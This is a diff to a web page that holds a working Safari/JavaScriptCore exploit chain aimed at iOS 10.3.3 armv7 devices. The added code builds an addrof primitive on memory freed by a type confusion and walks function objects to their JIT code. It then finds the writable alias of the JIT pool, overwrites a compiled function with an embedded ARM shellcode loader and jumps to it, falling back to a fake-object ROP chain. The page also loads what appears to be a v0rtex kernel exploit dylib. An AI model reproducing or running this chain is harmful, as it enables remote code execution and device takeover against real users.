@@ -1,27 +1,280 @@
 <!doctype html><html><head><meta charset="utf-8"></head><body style="background:#000;color:#eee;font:16px -apple-system,Helvetica"><meta name="viewport" content="width=device-width"><h3 id="s" style="margin:12px;font-weight:400;word-break:break-all">loading</h3>
+<pre id="log" style="margin:12px;font:12px ui-monospace,Menlo,monospace;color:#9f9;white-space:pre-wrap;word-break:break-all"></pre>
 <script>
-function mark(m){ try{ var e=document.getElementById('s'); if(e) e.textContent=m; }catch(_){} try{ (new Image()).src='/log?d='+encodeURIComponent(m); }catch(_){} }
+var __t0=Date.now(), __lines=[];
+function mark(m){
+  try{ var e=document.getElementById('s'); if(e) e.textContent=m; }catch(_){}
+  try{
+    var el=document.getElementById('log');
+    var t=((Date.now()-__t0)/1000).toFixed(1);
+    __lines.push('['+t+'s] '+m); if(__lines.length>120) __lines.shift();
+    if(el){ el.textContent=__lines.join('\n'); }
+    try{ localStorage.setItem('tessera_log', __lines.slice(-80).join('\n')); }catch(_){}
+  }catch(_){}
+  try{ (new Image()).src='/log?d='+encodeURIComponent(m); }catch(_){}
+}
+try{ var prev=localStorage.getItem('tessera_log');
+  if(prev){ var el=document.getElementById('log');
+    el.textContent='--- previous run ---\n'+prev+'\n--- this run ---\n'; }
+}catch(_){}
 function retry(why){
   var m=/[?&]a=(\d+)/.exec(location.search), n=m?+m[1]:0;
   if(n>=20){ mark('GIVEUP '+why); return; }
   mark('RETRY '+why+' '+(n+1));
   var base=location.pathname.split('/').pop() || 'run.html';
-  setTimeout(function(){ location.replace(base+'?a='+(n+1)+'&x='+Date.now()); }, 400);
+  // keep the landing selector across retries so A/B loops survive reloads
+  var lm=/[?&]land=([a-z]+)/.exec(location.search), ls=lm?'&land='+lm[1]:'';
+  setTimeout(function(){ location.replace(base+'?a='+(n+1)+'&x='+Date.now()+ls); }, 400);
 }
 window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
 </script>
 <script>var CVE7117_NOAUTO=1;</script>
 <script src="cve7117.js?v=9"></script>
-<script src="v0map.js?v=1795840249"></script>
+<script src="v0map.js?v=1795845964"></script>
 <script>
 (function(){
   function fn(addr,go){ var x=addr; if(go) new x(x=function(){}); }
   function g(x){ return x*3+1; }
+  // fx: the JIT-overwrite landing target.  Its body is a long dependency
+  // chain so the DFG/baseline output is >= 1 KB (the loader blob is 960
+  // bytes and must fit inside fx's own code region, not spill onto the
+  // neighbours).  The first op embeds the 0x73737373 magic, which the DFG
+  // materialises with movw/movt near the entry: the page identifies fx's
+  // code by finding that constant before overwriting anything.
+  function fx(a,b,c){
+    var t=a^0x73737373;
+    t=(t+a)|0; t=t^b; t=(t*3)|0; t=t-c|0; t=t^a; t=(t*5)|0; t=t+b|0; t=t^c; t=(t*7)|0; t=t-a|0;
+    t=(t+b)|0; t=t^c; t=(t*9)|0; t=t-a|0; t=t^b; t=(t*11)|0; t=t+c|0; t=t^a; t=(t*13)|0; t=t-b|0;
+    t=(t+c)|0; t=t^a; t=(t*15)|0; t=t-b|0; t=t^c; t=(t*17)|0; t=t+a|0; t=t^b; t=(t*19)|0; t=t-c|0;
+    t=(t+a)|0; t=t^c; t=(t*21)|0; t=t-b|0; t=t^a; t=(t*23)|0; t=t+c|0; t=t^b; t=(t*25)|0; t=t-a|0;
+    t=(t+b)|0; t=t^a; t=(t*27)|0; t=t-c|0; t=t^b; t=(t*29)|0; t=t+a|0; t=t^c; t=(t*31)|0; t=t-b|0;
+    t=(t+c)|0; t=t^b; t=(t*33)|0; t=t-a|0; t=t^c; t=(t*35)|0; t=t+b|0; t=t^a; t=(t*37)|0; t=t-c|0;
+    t=(t+a)|0; t=t^c; t=(t*39)|0; t=t-b|0; t=t^a; t=(t*41)|0; t=t+c|0; t=t^b; t=(t*43)|0; t=t-a|0;
+    t=(t+b)|0; t=t^a; t=(t*45)|0; t=t-c|0; t=t^b; t=(t*47)|0; t=t+a|0; t=t^c; t=(t*49)|0; t=t-b|0;
+    t=(t+c)|0; t=t^b; t=(t*3)|0; t=t-a|0; t=t^c; t=(t*5)|0; t=t+b|0; t=t^a; t=(t*7)|0; t=t-c|0;
+    t=(t+a)|0; t=t^b; t=(t*9)|0; t=t-c|0; t=t^a; t=(t*11)|0; t=t+b|0; t=t^c; t=(t*13)|0; t=t-a|0;
+    t=(t+b)|0; t=t^c; t=(t*15)|0; t=t-a|0; t=t^b; t=(t*17)|0; t=t+c|0; t=t^a; t=(t*19)|0; t=t-b|0;
+    t=(t+c)|0; t=t^a; t=(t*21)|0; t=t-b|0; t=t^c; t=(t*23)|0; t=t+a|0; t=t^b; t=(t*25)|0; t=t-c|0;
+    t=(t+a)|0; t=t^c; t=(t*27)|0; t=t-b|0; t=t^a; t=(t*29)|0; t=t+c|0; t=t^b; t=(t*31)|0; t=t-a|0;
+    t=(t+b)|0; t=t^a; t=(t*33)|0; t=t-c|0; t=t^b; t=(t*35)|0; t=t+a|0; t=t^c; t=(t*37)|0; t=t-b|0;
+    t=(t+c)|0; t=t^b; t=(t*39)|0; t=t-a|0; t=t^c; t=(t*41)|0; t=t+b|0; t=t^a; t=(t*43)|0; t=t-c|0;
+    t=(t+a)|0; t=t^b; t=(t*45)|0; t=t-c|0; t=t^a; t=(t*47)|0; t=t+b|0; t=t^c; t=(t*49)|0; t=t-a|0;
+    t=(t+b)|0; t=t^c; t=(t*3)|0; t=t-a|0; t=t^b; t=(t*5)|0; t=t+c|0; t=t^a; t=(t*7)|0; t=t-b|0;
+    t=(t+c)|0; t=t^a; t=(t*9)|0; t=t-b|0; t=t^c; t=(t*11)|0; t=t+a|0; t=t^b; t=(t*13)|0; t=t-c|0;
+    t=(t+a)|0; t=t^c; t=(t*15)|0; t=t-b|0; t=t^a; t=(t*17)|0; t=t+c|0; t=t^b; t=(t*19)|0; t=t-a|0;
+    t=(t+b)|0; t=t^a; t=(t*21)|0; t=t-c|0; t=t^b; t=(t*23)|0; t=t+a|0; t=t^c; t=(t*25)|0; t=t-b|0;
+    t=(t+c)|0; t=t^b; t=(t*27)|0; t=t-a|0; t=t^c; t=(t*29)|0; t=t+b|0; t=t^a; t=(t*31)|0; t=t-c|0;
+    t=(t+a)|0; t=t^b; t=(t*33)|0; t=t-c|0; t=t^a; t=(t*35)|0; t=t+b|0; t=t^c; t=(t*37)|0; t=t-a|0;
+    t=(t+b)|0; t=t^c; t=(t*39)|0; t=t-a|0; t=t^b; t=(t*41)|0; t=t+c|0; t=t^a; t=(t*43)|0; t=t-b|0;
+    t=(t+c)|0; t=t^a; t=(t*45)|0; t=t-b|0; t=t^c; t=(t*47)|0; t=t+a|0; t=t^b; t=(t*49)|0; t=t-c|0;
+    return t|0;
+  }
+  // Landing selector: 'jit' (default) = JIT-code overwrite first, the fake
+  // object/ROP chain as fallback; 'old' = the proven chain only; 'jitonly' =
+  // the overwrite path without the fallback (clean A/B on device).
+  var LAND=(function(){ var m=/[?&]land=([a-z]+)/.exec(location.search); return (m&&m[1])||'jit'; })();
+
+  // ---- addrof for any object through the groomed butterfly ----
+  // big's butterfly IS the freed 1 MB block that `victim` still views.
+  // big[0]'s payload word sits at victim[s.found] (that is where the scan
+  // found the first marker), so big[j] lives at victim[s.found + 2*j].
+  function addrof(s, obj){
+    var K=60001;                       // odd, far from found/2 and big[0]
+    s.big[K]=obj;
+    var a=s.victim[s.found+2*K]>>>0;
+    s.big[K]=0;                        // leave no stray cell pointer behind
+    return a;
+  }
+
+  // ---- walk JSFunction -> executable -> JITCode -> code start ----
+  // Offsets (arm32, iOS 10.3.3 WebContent, JSC 603.x):
+  //   JSFunction + 0x14 = m_executable -- device-proven walk (exec22.html,
+  //     report 98; the build has m_scope@0xC, m_intrinsic@0x10,
+  //     m_executable@0x14).  The safari-603-branch tip layout
+  //     (m_executable@0x10 after JSCallee/intrinsic refactors) is tried
+  //     second; each candidate is validated before it is dereferenced.
+  //   executable + 0x14 = m_jitCodeForCall -- ExecutableBase:
+  //     m_numParametersForCall@8, m_numParametersForConstruct@0xC,
+  //     m_intrinsic@0x10, m_jitCodeForCall@0x14 (safari-603 ExecutableBase.h).
+  //   JITCode + 0x0C = m_ref.m_codePtr -- vptr@0, ThreadSafeRefCounted
+  //     m_refCount@4, m_jitType@8 (safari-603 JITCode.h).
+  function walkFunction(fnAddr, poolStart){
+    var execOffs=[0x14, 0x10];
+    for (var e=0;e<execOffs.length;e++){
+      var eo=execOffs[e];
+      var exec=G.rd32((fnAddr+eo)>>>0);
+      if (!exec || exec<0x100000 || exec>=0x7f000000) continue;
+      var stru=G.rd32(exec);                       // raw Structure* on this build
+      if (!stru || stru<0x100000 || stru>=0x7f000000) continue;
+      var jc=G.rd32((exec+0x14)>>>0);              // m_jitCodeForCall
+      if (!jc || jc<0x100000 || jc>=0x7f000000) continue;
+      var vt=G.rd32(jc);                           // vtable -> shared cache
+      var rc=G.rd32((jc+4)>>>0);                   // refcount
+      var jt=G.rd32((jc+8)>>>0)&255;               // JITCode::JITType
+      if (vt<0x18000000 || vt>=0x7f000000) continue;
+      if (rc<1 || rc>64) continue;
+      if (jt<3 || jt>5) continue;                  // BaselineJIT=3, DFGJIT=4
+      var code=G.rd32((jc+12)>>>0);                // code start, Thumb bit set
+      if (!code || !(code&1)) continue;            // armv7 JIT code is Thumb
+      var c=(code&~1)>>>0;
+      if (c<poolStart || c>=((poolStart+0x1000000)>>>0)) continue;
+      return {ok:true, exec:exec, jc:jc, code:code, jt:jt, execOff:eo};
+    }
+    return {ok:false, why:'walk-failed'};
+  }
+
+  // ---- the writable alias of the JIT pool ----
+  // jitWriteFunction on this build (report 97) is
+  //     movw r1, :lower16:(G-here) ; movt r1, :upper16:(G-here)
+  //     add r1, pc ; ldr r1, [r1] ; add r0, r1 ; mov r1,r2 ; mov r2,r3 ; b memcpy
+  // so the write destination for pool offset `off` is rd32(G) + off.  The
+  // device-proven ROP (reports 98/157) passes exactly such pool-relative
+  // offsets; decoding G here lets plain JS stores hit the same alias.
+  function findMirror(jwf, slide){
+    if (!jwf || jwf<0x1000000 || jwf>=0x7f000000)
+      return {ok:false, why:'bad-jwf '+G.H(jwf||0)};
+    mark('JWFREAD '+G.H(jwf));
+    var b=G.readBytes((jwf&~1)>>>0, 32);
+    if (!b) return {ok:false, why:'jwfunreadable'};
+    var hx=[]; for (var i=0;i<b.length;i++) hx.push(('0'+b[i].toString(16)).slice(-2));
+    mark('JWF '+hx.join(''));
+    var hw=[]; for (var i=0;i+1<b.length;i+=2) hw.push(b[i]|(b[i+1]<<8));
+    // armv7 genericWriteToJITRegion: the alias base lives in the static global
+    // startOfFixedWritableMemoryPool, loaded through a PC-relative literal.
+    // Find ldr.w rX,[pc,#imm12] (0xF8DF), resolve the literal, then read the
+    // slot to get the alias.
+    for (var k=0;k+1<hw.length;k++){
+      if (hw[k]!==0xF8DF) continue;
+      var imm=hw[k+1]&0xFFF, lit=(((jwf&~1)>>>0)+k*2+4&~3)+imm;
+      var v=G.rd32(lit>>>0);
+      mark('JWL lit='+G.H(lit)+' v='+G.H(v));
+      if (!v || v>=0x7f000000 || v<0x1000000) continue;
+      if ((v&0xfff)===0){ mark('JWM alias='+G.H(v)); return {ok:true,g:lit,mirror:v}; }
+      var v2=G.rd32(v);
+      mark('JWS slot='+G.H(v)+' alias='+G.H(v2));
+      if (v2 && (v2&0xfff)===0 && v2>=0x1000000 && v2<0x7f000000)
+        return {ok:true,g:v,mirror:v2};
+    }
+    return {ok:false, why:'no-ldr-alias'};
+    var adr=-1;
+    for (var k2=hi+2;k2<=hi+5 && k2<hw.length;k2++){
+      if ((hw[k2]&0xF800)===0xA000 && ((hw[k2]>>8)&7)===1){ adr=k2; break; }
+    }
+    if (adr<0) return {ok:false, why:'no-adr'};
+    var adrAddr=(((jwf&~1)>>>0)+adr*2)>>>0;
+    var g=((adrAddr+4)&~3)+(((himm<<16)|limm)|0);   // signed pc-relative offset
+    g=g>>>0;
+    var slot=(0x3864d550+slide)>>>0;                // the jwf pointer's own slot
+    var d=(g-slot)|0; if (d<0) d=-d;
+    if (g<0x18000000 || g>=0x7f000000 || d>0x100000)
+      return {ok:false, why:'bad-global '+G.H(g)};
+    var mirror=G.rd32(g);
+    if (!mirror || (mirror&0xfff) || mirror<0x1000000 || mirror>=0x7f000000)
+      return {ok:false, why:'bad-mirror '+(mirror?G.H(mirror):'0')};
+    return {ok:true, g:g, mirror:mirror};
+  }
+
+  // ---- the JIT-code-overwrite landing ----
+  // Copies the patched loader blob (plus a 2-byte Thumb `bx pc` stub that
+  // switches to ARM, because the loader blob is .arm and JSC enters fx's
+  // code in Thumb) over fx's JIT body through the pool's writable alias,
+  // verifies it through the executable view, then calls fx() normally.
+  // Every failure logs a specific JITREASON and returns false, so the page
+  // falls back to the device-proven fake-object/ROP landing.
+  function landJIT(s, probe, p, hdr, poolStart, jwf, slide, scw, pr){
+    var fxAddr=addrof(s, fx);
+    if (!fxAddr){ mark('JITREASON no-fx-addr'); return false; }
+    mark('J1 fx='+G.H(fxAddr));
+
+    var w=walkFunction(fxAddr, poolStart);
+    if (!w.ok){ mark('JITREASON '+w.why); return false; }
+    mark('J2 exec='+G.H(w.exec)+' jit='+G.H(w.jc)+' code='+G.H(w.code)+
+         ' tier='+w.jt+' execOff=0x'+w.execOff.toString(16));
+
+    // identification: fx's 0x73737373 magic must appear in its own bytes
+    var cb=G.readBytes((w.code&~1)>>>0, 128);
+    var magic=0;
+    if (cb){
+      var hw2=[]; for (var i2=0;i2+1<cb.length;i2+=2) hw2.push(cb[i2]|(cb[i2+1]<<8));
+      function movImm2(k){
+        if (k+1>=hw2.length) return -1;
+        var w0=hw2[k], w1=hw2[k+1];
+        var isW=(w0&0xFBF0)===0xF240, isT=(w0&0xFBF0)===0xF2C0;
+        if ((!isW && !isT) || ((w1>>15)&1)) return -1;
+        return ((((w0&15)<<12)|(((w0>>10)&1)<<11)|(((w1>>12)&7)<<8)|(w1&255))>>>0);
+      }
+      for (var k3=0;k3+3<hw2.length;k3++){
+        var v1=movImm2(k3), v2=movImm2(k3+2);
+        if (v1===0x7373 && v2===0x7373 && ((hw2[k3+1]>>8)&15)===((hw2[k3+3]>>8)&15)){ magic=1; break; }
+        var wv=(hw2[k3]|(hw2[k3+1]<<16))>>>0;
+        if (wv===0x73737373){ magic=1; break; }
+      }
+    }
+    mark('J4 magic '+(magic?'ok':'MISSING (proceeding: pointer walk is authoritative)'));
+
+    var dst;
+    var direct=(location.search.indexOf('direct=1')>=0);
+    if (direct){
+      dst=(w.code&~1)>>>0;
+      if (dst<poolStart || dst>=poolStart+0x1000000){
+        mark('JITREASON bad-direct-dst '+G.H(dst)); return false; }
+      mark('JD direct dst='+G.H(dst)+' (iOS10 RWX pool, no mirror)');
+    } else {
+      var mA=findMirror(jwf, slide);
+      if (!mA.ok){ mark('JITREASON '+mA.why); return false; }
+      var off=((w.code&~1)-poolStart)>>>0;
+      dst=(mA.mirror+off)>>>0;
+      mark('J3 global='+G.H(mA.g)+' mirror='+G.H(mA.mirror)+' off='+G.H(off)+' dst='+G.H(dst));
+    }
+
+    // the alias must show the same bytes as the executable view before it
+    // is trusted with a write
+    var same=0;
+    for (var i3=0;i3<3;i3++){
+      var ex=G.rd32(((w.code&~1)+i3*4)>>>0), al=G.rd32((dst+i3*4)>>>0);
+      if (ex===al) same++;
+    }
+    mark('J3V alias='+same+'/3');
+    if (same<3){ mark('JITREASON alias-mismatch'); return false; }
+
+    // write: ta[0]=0x4778 (thumb `bx pc`, 2 bytes) -> ARM at dst+4, so the
+    // .arm loader blob starts at word 1 (byte 4); bytes 2-3 are never executed
+    var ta=G.buildFakeTA(s, p, hdr, dst, scw.length+1);
+    if (!ta){ mark('JITREASON nofake'); return false; }
+    ta[0]=0x4778;
+    for (var i4=0;i4<scw.length;i4++) ta[i4+1]=scw[i4]>>>0;
+
+    // verify through the EXECUTABLE view: the pool side must read back the blob
+    var vb=G.readBytes(((w.code&~1)+4)>>>0, 16);
+    var okv=false, w0=0;
+    if (vb){
+      okv=true;
+      for (var i5=0;i5<4;i5++){
+        var vv=(vb[i5*4]|(vb[i5*4+1]<<8)|(vb[i5*4+2]<<16)|(vb[i5*4+3]<<24))>>>0;
+        if (i5===0) w0=vv;
+        if (vv!==(scw[i5]>>>0)) okv=false;
+      }
+    }
+    mark('J4V verify '+(okv?'ok':'MISMATCH')+' w0='+G.H(w0)+' want='+G.H(scw[0]>>>0));
+    if (!okv){ mark('JITREASON verify-failed'); return false; }
+
+    // armv7 hygiene without a flush call: stream fresh data through L1-D so
+    // the stores that wrote the blob are cleaned towards L2 before the
+    // first instruction fetch (JSC's own flush is sys_cache_control, report
+    // 102, which a page cannot call; measured behaviour on this device is
+    // that freshly written JIT code executes, reports 98/101/157).
+    for (var i6=0;i6<20000;i6++) pr[i6&0xFFFF]=i6;
+
+    mark('J5 CALL fx()');
+    fx();                                  // the loader takes over; no return
+    mark('J6 CALL-RETURNED stale code ran');
+    return false;                          // stale: fall back to the chain
+  }
 
     // --- async fetch with a repaint between stages, so the status line
     //     always shows the last thing that happened ---
     var names=['pad.bin'];
-    var dylibName='v0rtex.dylib?v=1795840249';
+    var dylibName='v0rtex.dylib?v=1795845964';
     function getBin(url, cb, eb){
       var x=new XMLHttpRequest(); x.open('GET',url,true); x.responseType='arraybuffer';
       x.onload=function(){ if(x.status!==200){ eb('st '+x.status); return; } cb(new Uint8Array(x.response)); };
@@ -64,6 +317,12 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     mark('START');
     var ws=0; for (var i=0;i<20000;i++) ws += g(i);
     mark('GW');
+    // warm fx (1200 calls clears the DFG tier-up threshold); its DFG
+    // compile runs in the background while the groom and the relocation
+    // below execute, so by the time the walk reads fx's jitCode pointer it
+    // is usually the installed DFG code.
+    var ws2=0; for (var iw=0;iw<1200;iw++) ws2=(ws2+fx(iw,3,5))|0;
+    mark('FW');
     // Drain the allocator of free 1 MB blocks and pin them, so the block the
     // type confusion frees is the only one the butterfly can land on.
     var pins = [];
@@ -123,11 +382,6 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
       return;
     }
     mark('POOL '+G.H(poolStart));
-    for (var i=0;i<1024;i++) probe[i]=0;
-    var fstruct=(p+0x400)>>>0, fclass=(p+0x500)>>>0, rop=(p+0x600)>>>0, sc=(p+0x800)>>>0;
-    probe[0]=fstruct; probe[1]=0x00080000; probe[7]=rop; probe[8]=popg;
-    probe[(0x400/4)+11]=fclass;
-    probe[(0x500/4)+11]=longjmp;
     var scw=[3818913792, 3852407632, 3800111617, 3818921991, 3852415908, 3823128576, 3818938368, 3912040544, 3852419872, 3778019124, 3800944648, 3785388032, 3814129664, 2852126742, 3852428112, 3814064128, 167772178, 3801046997, 3852444520, 3834986500, 3766906884, 3852407552, 3766554631, 3818922242, 3780182018, 704643078, 3785359367, 3852407528, 3818921991, 3852419792, 3778019124, 3813670912, 2852126723, 3797590017, 452984815, 3942645759, 3925868704, 3852436156, 3852440252, 3785400327, 3839406081, 3838488577, 3797520385, 452984827, 3852436164, 3852440244, 3835207684, 3885477898, 3767250951, 3884429322, 3797520385, 452984825, 3852419700, 3785359367, 3852407460, 3818921989, 3778019124, 3785392128, 3852419676, 3852403344, 3766484999, 3852407436, 3818921987, 3778019124, 3767042048, 3818913795, 3801026560, 3925868545, 544744788, 30757, 3785367559, 3785371656, 3852419628, 3778019124, 3852419616, 3818913794, 3785363463, 3852411424, 3778019124, 3818913792, 3852407344, 3818921987, 3852415504, 3823128576, 3818938368, 3818954752, 3818962944, 3912045664, 3852419552, 3778019124, 3800944656, 3785392128, 3814195200, 2852126800, 3818913795, 3801026560, 3925868545, 544744787, 30757, 3852411364, 3785371656, 3852419512, 3778019124, 3818913792, 3852407276, 3818921987, 3852415408, 3823128576, 3818938368, 3818954752, 3818962944, 3912045664, 3852419456, 3778019124, 3800944656, 3785392128, 3814195200, 2852126778, 3818913795, 3801026560, 3925868545, 544744787, 30757, 3852411296, 3785371656, 3852419416, 3778019124, 3818913792, 3852407184, 3818921987, 3852415312, 3823128576, 3818938368, 3818954752, 3818962944, 3912045664, 3852419360, 3778019124, 3800944656, 3785392128, 3814195200, 2852126756, 3818913795, 3801026560, 3925868545, 544744787, 30757, 3852411204, 3785371656, 3852419320, 3778019124, 3852403000, 3852419352, 3778019124, 3785392128, 3814195200, 167772170, 3818913795, 3801026560, 3925868545, 544744781, 30757, 3785367560, 3852415240, 3852419260, 3778019124, 3852439804, 3925868555, 3818913795, 3801026560, 3925868544, 88, 3852419228, 3778019124, 3925868565, 3852439732, 3925868546, 3852439752, 3925868544, 3852439748, 3785412616, 3767390217, 3818958848, 3818913795, 3801026560, 3925868545, 544744788, 30757, 3785367559, 3785371656, 3852419156, 3778019124, 3852419164, 3766763527, 3852402776, 3852406872, 3778019124, 3942645758, 3852419156, 3778019124, 3851431936, 3818913795, 3801026560, 3925868545, 544744774, 30757, 3785367559, 3852419088, 3778019124, 3942645746, 286331137, 286331138, 286331139, 286331140, 286331141, 286331142, 286331143, 286331144, 286331145, 286331146, 286331147, 286331148, 1048576, 286331150, 286331151, 286331152, 286331153, 286331154, 286331155, 262144, 65536, 131072, 16515072, 8388608, 4194304, 2097152, 1048576, 524288, 6, 6146];
     scw[210]=(V0MAP.extra.mmap+slide)>>>0;
     scw[211]=(V0MAP.extra.mprotect+slide)>>>0;
@@ -145,8 +399,30 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     scw[224]=(V0MAP.extra.malloc+slide)>>>0;
     scw[225]=V0MAP.textend;
     scw[226]=V0MAP.datasize;
-    scw[227]=0x1802;
+    scw[227]=0x1002;
     scw[228]=(poolStart>>>0);
+    for (var i=0;i<scw.length;i++) probe[(0x800/4)+i]=scw[i];
+
+    // ---- landing 1: JIT-code overwrite (default).  Falls back to the
+    // fake-object/ROP chain (the pre-158 path) unless ?land=old forces the
+    // chain or ?land=jitonly forbids the fallback (clean A/B). ----
+    if (LAND !== 'old') {
+      try {
+        var lj=landJIT(s, probe, p, hdr, poolStart, jwf, slide, scw, pins[23]);
+        if (lj) return;                       // landed: the loader never returns
+      } catch(e){ mark('JITEX '+(''+e).slice(0,80)); }
+      if (LAND==='jitonly'){ mark('GIVEUP jitonly'); return; }
+      mark('JITFB falling back to chain');
+    }
+
+    // ---- landing 2 (proven): fake JSCell + longjmp ROP, loader copied
+    // into g's JIT slot by jitWriteFunction, cache-flushed, jumped to ----
+    for (var i=0;i<1024;i++) probe[i]=0;
+    var fstruct=(p+0x400)>>>0, fclass=(p+0x500)>>>0, rop=(p+0x600)>>>0, sc=(p+0x800)>>>0;
+    probe[0]=fstruct; probe[1]=0x00080000; probe[7]=rop; probe[8]=popg;
+    probe[(0x400/4)+11]=fclass;
+    probe[(0x500/4)+11]=longjmp;
+    s.big[0]=0;                    // drop any forged cell the JIT path made
     for (var i=0;i<scw.length;i++) probe[(0x800/4)+i]=scw[i];
     var G1=((0x1a0e003e+slide)|1)>>>0;
     var G2=((0x1b0e1bf8+slide)|1)>>>0;
